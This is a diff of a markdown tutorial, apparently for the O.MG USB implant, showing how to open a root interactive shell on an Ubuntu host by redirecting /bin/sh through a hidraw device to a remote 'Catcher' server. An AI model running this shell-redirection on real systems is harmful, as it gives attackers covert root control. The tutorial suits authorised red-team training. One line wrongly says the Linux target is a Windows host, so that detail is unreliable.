@@ -88,30 +88,28 @@ For this step, we will manually setup the Target Host to get a feel for how ever
 For this tutorial we'll be using Ubuntu 22.04, all actions need to be preformed as `root`.
 
 - Open Terminal
-- If not already logged in as root do 
-  
-  `sudo -i`
+- If not already logged in as root do `sudo -i`
 - Find the HID Device on Linux
   In order to find the HID device run the following command:
+ 
   ```bash
   dmesg|grep -i "D3C0:D34D" |grep hiddev|grep hidraw|tail -n1|sed -e "s/.*hidraw/hidraw/g" -e "s/:.*//g"
   ```
-  
-  You should get a result such as:
+(_Note: You must know the Vendor ID and Product ID. This command utilizes the default Vendor and Product IDs. Adjust if needed._)  
+
+If successful, this should result in something similar to the output below:
   ```
   hidraw3
   ```
-  Use this in the next step where.
+Use this endpoint in the next step...
 
-  (Note: You must know the Vendor ID and Product ID. This command utilizes the default Vendor and Product IDs. Adjust if needed.)
-
-- Launch the shell:
+- Launch the shell with the correct endpoint:
   
-  ```bash
+```bash
  /bin/sh -i < /dev/hidraw3 > /dev/hidraw3 2>&1
-  ```
+```
 
-  This will not return any messages if successful. Now, your Linux device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
+This will not return any messages if successful. Now, your Linux device has initiated a Remote Shell via the O.MG Device over USB, and can be accessed by returning to the Linux "Catcher" server.
 
 
 ## 5. Connecting to the Shell
@@ -120,13 +118,13 @@ Go back to the Linux "Catcher" server, and the terminal window.
 You should now see the following:
 ```bash
 Connection received on 192.168.2.24 53856
-root@testbox:/root/#
+#
 ```
 
 You can now enter a command within this Terminal window, and it will execute on the Windows host.
 
 ```bash
-root@testbox:/root/# whoami
+# whoami
 root
 ```
 
